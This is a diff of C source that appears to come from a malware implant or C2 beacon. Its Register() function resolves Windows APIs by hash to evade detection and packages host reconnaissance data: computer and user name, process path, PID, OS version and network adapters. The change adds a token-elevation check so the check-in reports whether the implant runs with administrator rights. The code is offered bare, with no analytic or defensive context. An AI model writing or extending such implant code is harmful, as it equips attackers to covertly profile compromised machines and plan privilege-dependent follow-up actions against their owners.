@@ -56,6 +56,9 @@ BOOL Register(){
     typedef VOID (WINAPI* fn_GetNativeSystemInfo)(LPSYSTEM_INFO);
     typedef VOID (WINAPI* fn_RtlGetVersion)(POSVERSIONINFOEXW);
     typedef DWORD (WINAPI* fn_GetAdaptersInfo)(PIP_ADAPTER_INFO, PULONG);
+    typedef BOOL (WINAPI* fn_OpenProcessToken)(HANDLE, DWORD, PHANDLE);
+    typedef BOOL (WINAPI* fn_GetTokenInformation)(HANDLE, TOKEN_INFORMATION_CLASS, LPVOID, DWORD, PDWORD);
+    typedef BOOL (WINAPI* fn_Close)(HANDLE);
     typedef HLOCAL (WINAPI* fn_Alloc)(UINT, SIZE_T);
     typedef HLOCAL (WINAPI* fn_Free)(HLOCAL);
 
@@ -78,6 +81,10 @@ BOOL Register(){
     fn_GetAdaptersInfo    pAdapters = NULL;
     if (iphlp)
         pAdapters = (fn_GetAdaptersInfo)ResolveFuncH(iphlp, H_GetAdaptersInfo);
+
+    fn_OpenProcessToken    pOpenTok = adv ? (fn_OpenProcessToken)ResolveFuncH(adv, H_OpenProcessToken) : NULL;
+    fn_GetTokenInformation pGetTok  = adv ? (fn_GetTokenInformation)ResolveFuncH(adv, H_GetTokenInformation) : NULL;
+    fn_Close               pClose   = (fn_Close)ResolveFuncH(k32, H_CloseHandle);
 
     if (!pCompName || !pUserName || !pModPath || !pGetPid || !pAlloc || !pFree || !pOsVer)
         return FALSE;
@@ -155,7 +162,18 @@ BOOL Register(){
     #endif
 
     // elevated
-    PackageAddInt32(pkg, FALSE);
+    DWORD elevated = FALSE;
+    if (pOpenTok && pGetTok && pClose){
+        HANDLE hTok = NULL;
+        if (pOpenTok((HANDLE)-1, TOKEN_QUERY, &hTok)){
+            TOKEN_ELEVATION te = { 0 };
+            DWORD rl = 0;
+            if (pGetTok(hTok, (TOKEN_INFORMATION_CLASS)20, &te, sizeof(te), &rl))
+                elevated = te.TokenIsElevated ? TRUE : FALSE;
+            pClose(hTok);
+        }
+    }
+    PackageAddInt32(pkg, elevated);
 
     osver.dwOSVersionInfoSize = sizeof(osver);
     pOsVer(&osver);
